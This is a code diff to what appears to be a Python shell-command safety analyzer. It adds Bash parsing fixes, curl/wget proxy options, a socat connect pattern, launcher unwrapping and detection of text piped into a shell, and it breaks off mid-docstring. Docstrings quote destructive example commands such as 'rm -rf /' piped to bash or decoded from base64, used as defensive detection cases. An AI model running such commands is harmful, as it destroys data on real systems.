@@ -186,28 +186,40 @@ _CURL_VALUES = _CURL_PAYLOAD | {
     "-w",
     "-x",
     "-X",
+    "-U",
     "--connect-timeout",
+    "--connect-to",
     "--config",
     "--cookie",
     "--cookie-jar",
     "--header",
     "--max-time",
     "--output",
+    "--noproxy",
     "--output-dir",
+    "--preproxy",
     "--proxy",
+    "--proxy-user",
     "--referer",
     "--request",
+    "--resolve",
+    "--socks4",
+    "--socks4a",
+    "--socks5",
+    "--socks5-hostname",
     "--url",
     "--user",
     "--user-agent",
     "--write-out",
 }
 _WGET_VALUES = _WGET_PAYLOAD | {
+    "-e",
     "-O",
     "-o",
     "-P",
     "-U",
     "--directory-prefix",
+    "--execute",
     "--header",
     "--method",
     "--output-document",
@@ -237,6 +249,32 @@ _RSYNC_VALUES = {
     "--rsh",
 }
 _NC_VALUES = {"-i", "-p", "-s", "-w", "-m", "-q", "-W", "-X", "-x"}
+# The request goes to the proxy first; ``--connect-to`` and ``--resolve``
+# send it to another address than the URL names.
+_CURL_PROXY_OPTIONS = frozenset(
+    {
+        "-x",
+        "--proxy",
+        "--preproxy",
+        "--socks4",
+        "--socks4a",
+        "--socks5",
+        "--socks5-hostname",
+    }
+)
+_WGET_PROXY_SETTINGS = frozenset({"http_proxy", "https_proxy", "ftp_proxy"})
+# Curl honors lowercase ``http_proxy`` only; the other names in either case.
+_CURL_PROXY_VARIABLES = {
+    "http": ("http_proxy", "all_proxy", "ALL_PROXY"),
+    "https": ("https_proxy", "HTTPS_PROXY", "all_proxy", "ALL_PROXY"),
+}
+_WGET_PROXY_VARIABLES = {"http": ("http_proxy",), "https": ("https_proxy",)}
+_SOCAT_CONNECT = re.compile(
+    r"(?:TCP|UDP|SCTP|DCCP|UDPLITE|OPENSSL|SSL|DTLS|OPENSSL-DTLS)[46]?"
+    r"(?:-CONNECT|-SENDTO|-CLIENT|-DATAGRAM)?"
+    r"|SOCKS4A?|SOCKS5(?:-CONNECT)?|PROXY(?:-CONNECT)?",
+    re.I,
+)
 _REDIRECTS = {"<", "<<", "<<<", ">", ">>", "<>", ">|", "&>", ">&", "<&"}
 _FD_REDIRECT = re.compile(
     r"([0-9]+(?:\\\n[0-9]*)*)"
@@ -290,6 +328,7 @@ _ENV_WRAPPERS = frozenset(
 _SHELLS = frozenset({"ash", "bash", "dash", "ksh", "sh", "zsh"})
 _LIST_END = frozenset({";", "\n", "&", "&&", "||"})
 _PIPES = frozenset({"|", "|&"})
+_CASE_TERMINATORS = frozenset({";;", ";&", ";;&"})
 _WORD_STOP = _LIST_END | _PIPES | frozenset({"(", ")"})
 _DIRECTORY_COMMANDS = frozenset({"cd", "pushd", "popd"})
 _HYBRID_SCRIPT_HEADS = _READERS | _DIRECTORY_COMMANDS | {"command"}
@@ -475,6 +514,10 @@ class _DescriptorTarget(str):
         target.move = move
         target.unresolved = unresolved
         return target
+
+
+class _AmbiguousTarget(str):
+    """A redirect target with an unquoted brace list: Bash's ambiguous redirect."""
 
 
 class _ArgvWord(_LiteralRedirect):
@@ -1732,6 +1775,10 @@ class _InputRedirects:
 
     def apply(self, operator: str, target: str, heredoc: int | None = None) -> None:
         if self.failed:
+            return
+        if isinstance(target, _AmbiguousTarget):
+            # Bash opens nothing for it and the command does not run.
+            self.failed = True
             return
         fd = _printf_redirect_fd(operator)
         self.destinations.add(fd)
@@ -3117,12 +3164,15 @@ def _quote_expansion(value: str, double_quoted: bool) -> str:
     return shlex.quote(value)
 
 
-_BRACE_LIST = re.compile(r"\{[^\s{}'\"\\;|&()<>$]*,[^\s{}'\"\\;|&()<>$]*\}")
 _GLOB_CLASS = re.compile(r"\[([A-Za-z0-9]+)\]")
 _REGEX_INTERVAL = re.compile(r"\{(?:[0-9]+,[0-9]*|,[0-9]+)\}")
 # Nested ``$(...)`` / backticks re-enter brace expansion. Past this depth the
-# span stays intact; executing the body expands it from depth zero.
+# span stays intact; executing the body expands it from depth zero. The same
+# bound limits how deeply brace lists nest inside each other.
 _BRACE_SPAN_DEPTH = 32
+# A word expands to at most this many alternatives; a larger list stays whole.
+_BRACE_WORD_LIMIT = 32
+_LEXED_PLACEHOLDER = re.compile(r"\0literal[^\0]*\0")
 
 
 def _command_span_end(value: str, index: int) -> int | None:
@@ -3156,6 +3206,155 @@ def _double_quoted_substitution_end(value: str, index: int) -> int | None:
     if end is None or end <= index:
         return None
     return end
+
+
+def _double_quoted_end(text: str, index: int) -> int:
+    """Index just past the double-quoted string that opens at ``index``."""
+    index += 1
+    while index < len(text):
+        char = text[index]
+        if char == "\\":
+            index += 2
+            continue
+        if char == '"':
+            return index + 1
+        if text.startswith("${", index):
+            end = _parameter_end(text, index + 2, '"')
+            if end is not None:
+                index = end
+                continue
+        end = _double_quoted_substitution_end(text, index)
+        index = end if end is not None else index + 1
+    return len(text)
+
+
+def _brace_skip(text: str, index: int, *, lexed: bool = False) -> int | None:
+    """End of a span that brace expansion treats as one opaque piece.
+
+    Bash's brace scanner passes over quoted text, escapes, ``${...}``,
+    ``$(...)``, backticks, and arithmetic without looking inside them. A
+    lexed word has no quotes or escapes left: shlex removed them and quoted
+    punctuation is a placeholder, so only ``${...}`` remains to skip.
+    """
+    if text.startswith("${", index):
+        return _parameter_end(text, index + 2, "")
+    if lexed:
+        return None
+    char = text[index]
+    if char == "\\":
+        return min(index + 2, len(text))
+    if char == "'":
+        end = text.find("'", index + 1)
+        return len(text) if end == -1 else end + 1
+    if char == '"':
+        return _double_quoted_end(text, index)
+    if text.startswith("$((", index):
+        return _arithmetic_end(text, index + 1)
+    span_end = _command_span_end(text, index)
+    return span_end if span_end is not None and span_end > index else None
+
+
+def _brace_list(
+    text: str, index: int, *, lexed: bool = False
+) -> tuple[int, list[str]] | None:
+    """End and raw alternatives of the brace list that opens at ``index``.
+
+    Like Bash, the list closes at the matching ``}``, nested lists included,
+    and needs a comma at its own level. Opaque spans (see ``_brace_skip``)
+    cannot hold its comma or braces. An unquoted blank or shell metacharacter
+    ends the word, so no list closes past it.
+    """
+    depth = 0
+    commas: list[int] = []
+    position = index
+    while position < len(text):
+        end = _brace_skip(text, position, lexed=lexed)
+        if end is not None:
+            position = end
+            continue
+        char = text[position]
+        if not lexed and (char.isspace() or char in ";|&()<>"):
+            return None
+        if char == "{":
+            depth += 1
+            if depth > _BRACE_SPAN_DEPTH:
+                return None
+        elif char == "}":
+            depth -= 1
+            if not depth:
+                if not commas:
+                    return None
+                bounds = [index, *commas, position]
+                return position + 1, [
+                    text[start + 1 : stop]
+                    for start, stop in zip(bounds, bounds[1:], strict=False)
+                ]
+        elif char == "," and depth == 1:
+            commas.append(position)
+        position += 1
+    return None
+
+
+def _brace_words(fragment: str, depth: int = 0) -> list[str]:
+    """Every word one brace-list alternative expands to, nested lists included."""
+    if depth >= _BRACE_SPAN_DEPTH or "{" not in fragment:
+        return [fragment]
+    variants = [""]
+    start = index = 0
+    while index < len(fragment):
+        end = _brace_skip(fragment, index)
+        if end is not None:
+            index = end
+            continue
+        found = (
+            _brace_choices(fragment, index, depth) if fragment[index] == "{" else None
+        )
+        if found is None:
+            index += 1
+            continue
+        end, choices = found
+        if choices and len(variants) * len(choices) <= _BRACE_WORD_LIMIT:
+            prefix = fragment[start:index]
+            variants = [
+                word + prefix + choice for word in variants for choice in choices
+            ]
+            start = end
+        index = end
+    return [word + fragment[start:] for word in variants]
+
+
+def _brace_choices(
+    text: str, index: int, depth: int = 0
+) -> tuple[int, list[str]] | None:
+    """End of the brace list at ``index`` and the words it expands to.
+
+    The word list is empty when the list is too large to enumerate; the
+    caller then keeps it as written.
+    """
+    found = _brace_list(text, index)
+    if found is None:
+        return None
+    end, alternatives = found
+    if len(alternatives) > _BRACE_WORD_LIMIT:
+        return end, []
+    choices = [
+        word
+        for alternative in alternatives
+        for word in _brace_words(alternative, depth + 1)
+    ]
+    return end, choices if len(choices) <= _BRACE_WORD_LIMIT else []
+
+
+def _lexed_brace_list(token: str) -> bool:
+    """True when a lexed word still holds an unquoted brace list."""
+    if "{" not in token:
+        return False
+    word = _LEXED_PLACEHOLDER.sub("\0", token)
+    return any(
+        _brace_list(word, index, lexed=True) is not None
+        for index, char in enumerate(word)
+        if char == "{" and (not index or word[index - 1] != "$")
+    )
 
 
 def _expanded_command_span(value: str, index: int, end: int, depth: int) -> str:
@@ -3362,6 +3561,89 @@ class _CaseBraceScan:
             self.frames.append(_CaseBraceFrame("case_word", self.nest))
 
 
+_ASSIGNMENT_START = re.compile(r"[A-Za-z_][A-Za-z0-9_]*(?:\[[^\]\s]*\])?\+?=")
+
+
+class _WordBraceScan:
+    """Words whose brace lists Bash never expands into several words.
+
+    An assignment before the command name keeps ``a=X{2,3}`` whole, and so
+    does the word after a redirect operator. A here-string word and a heredoc
+    delimiter are never brace-expanded. Any other target would expand to
+    several words, which is an ambiguous redirect; the executor reports that
+    failure for the list it finds there (see ``_restore_redirect_target``).
+    Declaration builtins such as ``export a=X{2,3}`` take ordinary arguments,
+    so their lists still expand.
+    """
+
+    def __init__(self) -> None:
+        self.command_start = True
+        self.redirect_pending = False
+        self.role = ""
+        self.subscript_end = 0
+        self.function_name = False
+
+    def escaped_word(self) -> None:
+        """A word that opens with a backslash is never an assignment."""
+        self.role = "redirect" if self.redirect_pending else ""
+        if not self.redirect_pending:
+            self.command_start = False
+        self.redirect_pending = False
+
+    def feed(self, text: str, index: int, *, word_start: bool) -> None:
+        char = text[index]
+        previous = text[index - 1] if index else ""
+        if char in "<>":
+            if not text.startswith("(", index + 1):
+                self.redirect_pending = True
+            self.role = ""
+        elif char in "&|" and (previous in "<>" or text.startswith("&>", index)):
+            # Part of ``>&``, ``<&``, ``>|``, or ``&>``.
+            self.role = ""
+        elif char in "();&|\n":
+            self.command_start = True
+            self.redirect_pending = False
+            self.role = ""
+        elif char in " \t\r":
+            self.role = ""
+        elif word_start:
+            if self.redirect_pending:
+                self.role = "redirect"
+                self.redirect_pending = False
+            elif "0" <= char <= "9" and _FD_REDIRECT.match(text, index):
+                # The lexer consumes ``2>`` with its digits.
+                self.role = ""
+                self.redirect_pending = True
+            elif self.function_name:
+                # ``function NAME`` is followed by the body, a command position.
+                self.role = ""
+                self.function_name = False
+            elif self.command_start and (
+                assignment := _ASSIGNMENT_START.match(text, index)
+            ):
+                self.role = "assignment"
+                self.subscript_end = assignment.end()
+            else:
+                self.role = ""
+                prefix = (
+                    _CONDITIONAL_COMMAND_PREFIX.match(text, index)
+                    if self.command_start
+                    else None
+                )
+                if prefix is None:
+                    self.command_start = False
+                elif prefix.group() == "function":
+                    self.function_name = True
+
+    def keeps(self, text: str, index: int) -> bool:
+        """True when the list or class at ``index`` must stay one word."""
+        if text[index] == "{":
+            return bool(self.role)
+        # Only the subscript of ``a[1]=`` is protected; a class in the value
+        # keeps the read evidence it had.
+        return self.role == "assignment" and index < self.subscript_end
+
+
 def _expand_braces_and_classes(value: str, *, _depth: int = 0) -> str:
     """Enumerate bounded, unquoted brace lists and simple glob classes.
 
@@ -3377,7 +3659,7 @@ def _expand_braces_and_classes(value: str, *, _depth: int = 0) -> str:
     """
     value = _join_unquoted_continuations(value)
     regex_quantifier_offsets: set[int] = set()
-    if _BRACE_LIST.search(value):
+    if "{" in value and "," in value or "[" in value and "=" in value:
         _protect_shell_literals(
             value,
             group_braces=True,
@@ -3424,6 +3706,16 @@ def _expand_braces_and_classes(value: str, *, _depth: int = 0) -> str:
             index = span_end
             word_start = False
             continue
+        if (
+            quote != "'"
+            and value.startswith("${", index)
+            and (span_end := _parameter_end(value, index + 2, quote)) is not None
+        ):
+            # Bash never brace-expands inside ``${...}``. A substitution in
+            # the operand expands its own body when it runs.
+            index = span_end
+            word_start = False
+            continue
         if not quote and (char.isspace() or char in ";|&()<>"):
             suffix = value[start:index]
             parts.extend((" ".join(word + suffix for word in variants), char))
@@ -3438,28 +3730,23 @@ def _expand_braces_and_classes(value: str, *, _depth: int = 0) -> str:
             word_start = False
             index += 1
         else:
-            match = None
-            if (
-                not quote
-                and char == "{"
-                and index not in regex_quantifier_offsets
-                and (not index or value[index - 1] != "$")
-            ):
-                match = _BRACE_LIST.match(value, index)
-            elif not quote and char == "[":
-                match = _GLOB_CLASS.match(value, index)
-            if match:
-                inner = match.group()[1:-1]
-                choices = inner.split(",", 32) if char == "{" else list(inner[:33])
-                if len(variants) * len(choices) <= 32:
+            found: tuple[int, list[str]] | None = None
+            if not quote and index not in regex_quantifier_offsets:
+                if char == "{" and (not index or value[index - 1] != "$"):
+                    found = _brace_choices(value, index, _depth)
+                elif char == "[" and (glob := _GLOB_CLASS.match(value, index)):
+                    found = glob.end(), list(glob[1][: _BRACE_WORD_LIMIT + 1])
+            if found:
+                end, choices = found
+                if choices and len(variants) * len(choices) <= _BRACE_WORD_LIMIT:
                     prefix = value[start:index]
                     variants = [
                         word + prefix + choice
                         for word in variants
                         for choice in choices
                     ]
-                    start = match.end()
-                index = match.end()
+                    start = end
+                index = end
                 word_start = False
                 continue
             if char == quote:
@@ -3790,7 +4077,9 @@ def _protect_shell_literals(
         char: f"{marker}{index}\0" for index, char in enumerate("$=;&|()<>\n#`")
     }
     if group_braces:
-        protected.update({char: f"{marker}quoted{char}\0" for char in "*?[]{}~`"})
+        # A quoted comma cannot separate brace-list alternatives. Keeping it
+        # distinct lets the executor see which lists survived the brace pass.
+        protected.update({char: f"{marker}quoted{char}\0" for char in "*?[]{}~`,"})
         protected["!"] = f"{marker}bang\0"
         protected["time"] = f"{marker}time\0"
         protected["-p"] = f"{marker}timing\0"
@@ -3816,6 +4105,7 @@ def _protect_shell_literals(
     regex_operand = False
     pattern_depth = 0
     case_scan = _CaseBraceScan() if regex_quantifier_offsets is not None else None
+    word_scan = _WordBraceScan() if regex_quantifier_offsets is not None else None
     index = 0
     while index < len(text):
         char = text[index]
@@ -3856,6 +4146,8 @@ def _protect_shell_literals(
                 parts.append(char + nxt)
             if group_braces and not in_conditional and word_start and not quote:
                 conditional_command_start = False
+                if word_scan is not None:
+                    word_scan.escaped_word()
             word_start = False
             index += 2
             continue
@@ -3892,6 +4184,8 @@ def _protect_shell_literals(
                     case_scan.nest += 1
                 elif case_scan.nest:
                     case_scan.nest -= 1
+            if word_scan is not None and not in_conditional:
+                word_scan.feed(text, index, word_start=word_start)
             if not in_conditional:
                 # A literal [[ argument to a simple command does not put the
                 # following words in conditional pattern syntax.
@@ -4009,10 +4303,21 @@ def _protect_shell_literals(
             and not quote
             and char == "{"
             and (in_conditional or case_scan.preserve)
-            and _BRACE_LIST.match(text, index)
+            and _brace_list(text, index) is not None
         ):
             # A brace list here is one conditional word, case subject, or case
             # pattern. Expanding it would split the compound around it.
+            assert regex_quantifier_offsets is not None
+            regex_quantifier_offsets.add(index)
+        elif (
+            word_scan is not None
+            and not quote
+            and not in_conditional
+            and not pattern_depth
+            and char in "{["
+            and word_scan.keeps(text, index)
+        ):
+            # An assignment word or a redirect target is not split into words.
             assert regex_quantifier_offsets is not None
             regex_quantifier_offsets.add(index)
         if group_braces and in_conditional and not quote:
@@ -4240,7 +4545,7 @@ def _take_array_assignment(
         if token == ")":
             array = " ".join(tokens[start:end])
             return _ArrayAssignment(f"{tokens[index]}({array})"), end + 1
-        if token in (_WORD_STOP - {"\n"}) | {"()", ";;", ";&", ";;&"} or _is_redirect(
+        if token in (_WORD_STOP - {"\n"}) | {"()"} | _CASE_TERMINATORS or _is_redirect(
             token, literals
         ):
             break
@@ -4263,6 +4568,10 @@ def _restore_redirect_target(
 ) -> str:
     expanded = _expand_names(token, known) if known is not None else token
     target = _restore_shell_word(expanded, literals)
+    if operator not in {"<<", "<<<"} and _lexed_brace_list(token):
+        # The brace pass leaves a target's list whole. Bash expands it to
+        # several words and reports an ambiguous redirect.
+        return _AmbiguousTarget(target)
     if operator not in {"<&", ">&"}:
         return target
     unresolved = any(_word_expansions([expanded], literals)) or not (
@@ -4385,13 +4694,13 @@ def _function_header(
     opener = name_index + 1
     if tokens[opener : opener + 1] == ["()"]:
         opener += 1
-    elif strict and tokens[opener : opener + 2] == ["(", ")"]:
+    elif tokens[opener : opener + 2] == ["(", ")"]:
         opener += 2
     elif not keyword:
         return None
+    while opener < len(tokens) and tokens[opener] == "\n":
+        opener += 1
     if strict:
-        while opener < len(tokens) and tokens[opener] == "\n":
-            opener += 1
         if (
             opener >= len(tokens)
             or tokens[name_index] in _WORD_STOP | {"()", brace, _close_brace(braces)}
@@ -4399,7 +4708,12 @@ def _function_header(
         ):
             raise _InvalidShellSyntax(tokens[index])
         return tokens[name_index], opener
-    if opener >= len(tokens) or tokens[opener] != brace:
+    # The body is any compound command, not only a brace group.
+    if opener >= len(tokens) or not (
+        tokens[opener] in {brace, "(", "[["}
+        or tokens[opener] in _COMPOUND_PARSERS
+        or isinstance(literals.get(tokens[opener]), _ArithmeticExpression)
+    ):
         return None
     name = tokens[name_index]
     if (
@@ -4627,6 +4941,35 @@ def _conditional_end(tokens: list[str], opener: int, literals: dict[str, str]) -
     return end + 1
 
 
+def _parse_conditional_piece(
+    tokens: list[str],
+    index: int,
+    literals: dict[str, str],
+    closing: str,
+    *,
+    strict: bool = False,
+    redirects: bool = True,
+) -> tuple[_Piece, int] | None:
+    """Parse ``[[ ... ]]`` and, optionally, the redirects that follow it."""
+    try:
+        end = _conditional_end(tokens, index, literals)
+    except _InvalidShellSyntax:
+        if strict:
+            raise
+        return None
+    trailing: list[str] = []
+    after = end
+    if redirects:
+        trailing, after = _take_trailing_redirects(tokens, end, literals, closing)
+    words = tokens[index:end]
+    if strict:
+        return _Piece("cmd", words, redirects=trailing), after
+    # Conditional comparisons are operands. Actual redirects after the closing
+    # delimiter retain their shell meaning.
+    words = [_LiteralRedirect(word) if word in {"<", ">"} else word for word in words]
+    return _Piece("cmd", [*words, *trailing]), after
+
+
 def _parse_function_piece(
     tokens: list[str],
     index: int,
@@ -4643,19 +4986,22 @@ def _parse_function_piece(
         return None
     name, opener = header
     token = tokens[opener]
-    if strict and token not in {"(", _open_brace(braces)}:
+    if token not in {"(", _open_brace(braces)}:
         parser = _COMPOUND_PARSERS.get(token)
         if parser is not None:
             parsed = parser(
-                tokens, opener, depth + 1, braces, literals, closing, strict=True
+                tokens, opener, depth + 1, braces, literals, closing, strict=strict
             )
         elif token == "[[":
-            end_index = _conditional_end(tokens, opener, literals)
-            parsed = _Piece("cmd", tokens[opener:end_index]), end_index
+            parsed = _parse_conditional_piece(
+                tokens, opener, literals, closing, strict=strict, redirects=False
+            )
         else:
             parsed = _parse_arithmetic_piece(tokens, opener, literals, closing)
         if parsed is None:
-            raise _InvalidShellSyntax(token)
+            if strict:
+                raise _InvalidShellSyntax(token)
+            return None
         piece, index = parsed
         body = [(";", _Pipeline([piece], False))]
     else:
@@ -4809,9 +5155,9 @@ def _parse_for_piece(
     if depth >= 64 or index + 1 >= len(tokens):
         return None
     index += 2
-    if strict:
-        while index < len(tokens) and tokens[index] == "\n":
-            index += 1
+    # ``for NAME newline_list in`` and ``... ; newline_list do`` are both valid.
+    while index < len(tokens) and tokens[index] == "\n":
+        index += 1
     saw_in = False
     words: list[str] = []
     if index < len(tokens) and tokens[index] == "in":
@@ -4822,11 +5168,11 @@ def _parse_for_piece(
         ):
             words.append(tokens[index])
             index += 1
-    if (saw_in or strict) and index < len(tokens) and tokens[index] in {";", "\n"}:
+    # ``for NAME; do`` iterates the positional parameters.
+    if index < len(tokens) and tokens[index] in {";", "\n"}:
         index += 1
-    if strict:
-        while index < len(tokens) and tokens[index] == "\n":
-            index += 1
+    while index < len(tokens) and tokens[index] == "\n":
+        index += 1
     if index >= len(tokens) or tokens[index] != "do":
         return None
     index += 1
@@ -4861,9 +5207,9 @@ def _parse_case_piece(
         return None
     subject = tokens[index + 1]
     index += 2
-    if strict:
-        while index < len(tokens) and tokens[index] == "\n":
-            index += 1
+    # The grammar is ``case WORD newline_list in``.
+    while index < len(tokens) and tokens[index] == "\n":
+        index += 1
     if index < len(tokens) and tokens[index] == "in":
         index += 1
     elif strict or index >= len(tokens) or tokens[index] != "esac":
@@ -4888,11 +5234,11 @@ def _parse_case_piece(
             literals,
             depth + 1,
             closing,
-            terminators=frozenset({";;", ";&", ";;&", "esac"}),
+            terminators=_CASE_TERMINATORS | {"esac"},
             strict=strict,
         )
         term = ";;"
-        if index < len(tokens) and tokens[index] in {";;", ";&", ";;&"}:
+        if index < len(tokens) and tokens[index] in _CASE_TERMINATORS:
             term = tokens[index]
             index += 1
         arms.append((patterns, body, term))
@@ -4950,27 +5296,12 @@ def _parse_pipeline(
             index += 1
             continue
         if token == "[[":
-            try:
-                conditional_end = _conditional_end(tokens, index, literals)
-            except _InvalidShellSyntax:
-                if strict:
-                    raise
-            else:
-                redirects, after = _take_trailing_redirects(
-                    tokens, conditional_end, literals, closing
-                )
-                conditional_words = tokens[index:conditional_end]
-                if strict:
-                    pieces.append(_Piece("cmd", conditional_words, redirects=redirects))
-                else:
-                    # Conditional comparisons are operands. Actual redirects
-                    # after the closing delimiter retain their shell meaning.
-                    conditional_words = [
-                        _LiteralRedirect(word) if word in {"<", ">"} else word
-                        for word in conditional_words
-                    ]
-                    pieces.append(_Piece("cmd", [*conditional_words, *redirects]))
-                index = after
+            conditional = _parse_conditional_piece(
+                tokens, index, literals, closing, strict=strict
+            )
+            if conditional is not None:
+                piece, index = conditional
+                pieces.append(piece)
                 continue
         parsed_arithmetic = _parse_arithmetic_piece(tokens, index, literals, closing)
         if parsed_arithmetic is not None:
@@ -4981,8 +5312,7 @@ def _parse_pipeline(
             token == "function"
             or not _ASSIGN_WORD.fullmatch(token)
             and tokens[index + 1 : index + 2] == ["()"]
-            or strict
-            and tokens[index + 1 : index + 3] == ["(", ")"]
+            or tokens[index + 1 : index + 3] == ["(", ")"]
             and not _ASSIGN_WORD.fullmatch(token)
         ):
             parsed_fn = _parse_function_piece(
@@ -5046,14 +5376,15 @@ def _parse_pipeline(
             pieces.append(_Piece("brace" if brace_group else "sub", redirects, body))
             continue
         words: list[str] = []
+        # A reserved word such as ``esac``, ``fi``, ``done``, or ``else`` ends
+        # the list only in command position. As an argument it is a word.
         while (
             index < len(tokens)
             and tokens[index] not in _WORD_STOP
             and (
                 tokens[index] not in terminators
-                or strict
-                and words
-                and tokens[index] not in {";;", ";&", ";;&"}
+                or words
+                and tokens[index] not in _CASE_TERMINATORS
             )
         ):
             array = _take_array_assignment(tokens, index, literals, strict=strict)
@@ -6270,9 +6601,27 @@ def _after_sudo(words: list[str]) -> list[str]:
     return words[positions[index] :] if index < len(positions) else []
 
 
+def _unwrap_after_exec(
+    command: list[str], *, sudo: list[str] | None = None
+) -> tuple[list[str], str, bool]:
+    """``_unwrap_command`` that also follows a real shell ``exec`` builtin.
+
+    ``exec rm -rf /`` replaces the shell with ``rm``, so rules must see ``rm``.
+    The word after ``exec`` is looked up as an external program, so builtins
+    such as ``command`` are not peeled there. ``exec`` without a command
+    (``exec >log``) and invalid options keep argv.
+    """
+    builtin = _shell_builtin(command)
+    if builtin[:1] == ["exec"]:
+        child = _peel_exec(builtin)
+        if child:
+            return _unwrap_command(child, peel_builtins=False, sudo=sudo)
+    return _unwrap_command(command, sudo=sudo)
+
+
 def unwrap_command(command: list[str]) -> list[str]:
     """Drop sudo, command, env, and other wrappers that hide the real program."""
-    return _unwrap_command(command)[0]
+    return _unwrap_after_exec(command)[0]
 
 
 def is_environment_dump(command: list[str]) -> bool:
@@ -6300,14 +6649,14 @@ def is_environment_information_request(command: list[str]) -> bool:
 
 def unwrap_command_with_cwd(command: list[str], cwd: str) -> tuple[list[str], str]:
     """Return the invoked command and its directory after launcher options."""
-    invoked, directory, _failed = _unwrap_command(command)
+    invoked, directory, _failed = _unwrap_after_exec(command)
     return invoked, _resolve_path(directory, cwd) if directory else cwd
 
 
 def unwrap_command_with_sudo(command: list[str]) -> tuple[list[str], list[str]]:
     """Return the final invocation and any sudo reached along its wrapper chain."""
     sudo: list[str] = []
-    invoked, _directory, _failed = _unwrap_command(command, sudo=sudo)
+    invoked, _directory, _failed = _unwrap_after_exec(command, sudo=sudo)
     return invoked, sudo
 
 
@@ -8269,21 +8618,82 @@ def _xargs_command(producer: list[str], consumer: list[str]) -> list[str]:
     return [*command, *inputs]
 
 
-def _note_generated_file(words: list[str], cwd: str) -> None:
-    """``printf`` / ``echo`` redirected onto a file leaves that text for later tools."""
-    invoked = unwrap_command(words)
+def _literal_output(invoked: list[str]) -> str | None:
+    """Text a literal ``printf`` or ``echo`` writes to stdout, if known."""
     if not invoked:
-        return
+        return None
     program = posixpath.basename(invoked[0]).lower()
-    text: str | None = None
     if program == "printf" and len(invoked) >= 2:
-        text = _apply_printf(_decode_printf_escapes(invoked[1]), invoked[2:])
-    elif program == "echo":
+        return _apply_printf(_decode_printf_escapes(invoked[1]), invoked[2:])
+    if program == "echo":
         args = [
             word for word in invoked[1:] if word != "-n" and not word.startswith("-")
         ]
         newline = "-n" not in invoked[1:]
-        text = " ".join(args) + ("\n" if newline else "")
+        return " ".join(args) + ("\n" if newline else "")
+    return None
+
+
+def _decoded_stage(invoked: list[str], text: str) -> str | None:
+    """Output of ``base64 -d`` or ``openssl base64 -d`` given ``text`` on stdin."""
+    program = posixpath.basename(invoked[0]).lower()
+    words = invoked[1:]
+    if program == "openssl" and words[:1] in (["base64"], ["enc"]):
+        words = words[1:]
+        if invoked[1] == "enc" and not {"-base64", "-a"} & set(words):
+            return None
+        if "-in" in words or "-d" not in words:
+            return None
+    elif program == "base64":
+        if any(not word.startswith("-") for word in words):
+            # A file operand replaces stdin.
+            return None
+        if not any(
+            word == "--decode" or re.fullmatch(r"-[a-z]*d[a-z]*", word)
+            for word in words
+        ):
+            return None
+    else:
+        return None
+    try:
+        return base64.b64decode("".join(text.split()), validate=True).decode()
+    except (ValueError, UnicodeDecodeError):
+        return None
+
+
+def _piped_script(produced: list[list[str]]) -> str | None:
+    """Script text a literal ``echo``/``printf`` pipes into a shell's stdin.
+
+    ``echo 'rm -rf /' | bash`` and ``echo cm0g... | base64 -d | sh`` run the
+    text as shell code. Only literal producers and base64 decoders count.
+    """
+    invoked = [unwrap_command(stage) for stage in produced]
+    if len(invoked) < 2 or not all(invoked):
+        return None
+    shell = invoked[-1]
+    if posixpath.basename(shell[0]).lower() not in _SHELLS:
+        return None
+    shell_args = [shell[i] for i in _argument_indexes(shell, {})]
+    startup = _shell_startup(shell_args)
+    if not startup.runs or _startup_input_fd(shell_args, startup) != "0":
+        return None
+    if any(
+        option in {"<", "<<", "<<<", "<>"} and _uses_descriptor(option, "0")
+        for option, _ in command_arguments(shell[1:], set())
+    ):
+        return None
+    text = _literal_output(invoked[0])
+    for stage in invoked[1:-1]:
+        if text is None:
+            return None
+        text = _decoded_stage(stage, text)
+    return text
+
+
+def _note_generated_file(words: list[str], cwd: str) -> None:
+    """``printf`` / ``echo`` redirected onto a file leaves that text for later tools."""
+    invoked = unwrap_command(words)
+    text = _literal_output(invoked)
     if text is None:
         return
     for option, value in command_arguments(invoked[1:], set()):
@@ -8293,6 +8703,151 @@ def _note_generated_file(words: list[str], cwd: str) -> None:
             and value not in {"/dev/null", "/dev/zero"}
         ):
             remember_file(_resolve_path(value, cwd), text)
+
+
+# Launchers that run another program: options that take a separate value,
+# leading operands before the command, and options whose value is shell text.
+_LAUNCHERS: dict[str, tuple[frozenset[str], int, frozenset[str]]] = {
+    "su": (
+        frozenset({"-g", "-G", "-s", "-w", "--group", "--supp-group", "--shell"}),
+        -1,
+        frozenset({"-c", "--command", "--session-command"}),
+    ),
+    "runuser": (
+        frozenset(
+            {"-u", "-g", "-G", "-s", "-w", "--user", "--group", "--supp-group"}
+            | {"--shell", "--whitelist-environment"}
+        ),
+        0,
+        frozenset({"-c", "--command", "--session-command"}),
+    ),
+    "sg": (frozenset(), 1, frozenset({"-c"})),
+    "flock": (
+        frozenset({"-w", "-E", "--timeout", "--wait", "--conflict-exit-code"}),
+        1,
+        frozenset({"-c", "--command"}),
+    ),
+    "script": (
+        frozenset({"-t", "-T", "-I", "-O", "-B", "-E", "-m", "--timing"})
+        | frozenset(
+            {"--log-in", "--log-out", "--log-io", "--echo", "--logging-format"}
+        ),
+        -1,
+        frozenset({"-c", "--command"}),
+    ),
+    "chroot": (frozenset({"--userspec", "--groups"}), 1, frozenset()),
+    "doas": (frozenset({"-u", "-C"}), 0, frozenset()),
+    "pkexec": (frozenset({"--user"}), 0, frozenset()),
+    "strace": (
+        frozenset({"-o", "-e", "-p", "-s", "-u", "-E", "-a", "-b", "-I", "-O", "-S"})
+        | frozenset({"-P", "-X"}),
+        0,
+        frozenset(),
+    ),
+    "ltrace": (frozenset({"-o", "-e", "-p", "-s", "-u", "-a", "-n"}), 0, frozenset()),
+    "setarch": (frozenset(), 1, frozenset()),
+    "linux32": (frozenset(), 0, frozenset()),
+    "linux64": (frozenset(), 0, frozenset()),
+    "unshare": (
+        frozenset({"-S", "-G", "-R", "-w", "--setuid", "--setgid", "--root", "--wd"})
+        | frozenset({"--map-user", "--map-group", "--propagation", "--setgroups"}),
+        0,
+        frozenset(),
+    ),
+    "nsenter": (
+        frozenset({"-t", "-S", "-G", "--target", "--setuid", "--setgid"}),
+        0,
+        frozenset(),
+    ),
+    "prlimit": (frozenset({"-p", "--pid"}), 0, frozenset()),
+    "eatmydata": (frozenset(), 0, frozenset()),
+    "chrt": (frozenset(), 1, frozenset()),
+    "watch": (
+        frozenset({"-n", "-d", "-q", "--interval", "--differences", "--equexit"}),
+        0,
+        frozenset(),
+    ),
+}
+
+
+def _launched_command(invoked: list[str]) -> tuple[str, list[str]] | None:
+    """What a launcher such as ``su -c`` or ``chroot / cmd`` runs.
+
+    Returns ``("text", [script])`` for a ``-c`` shell string and
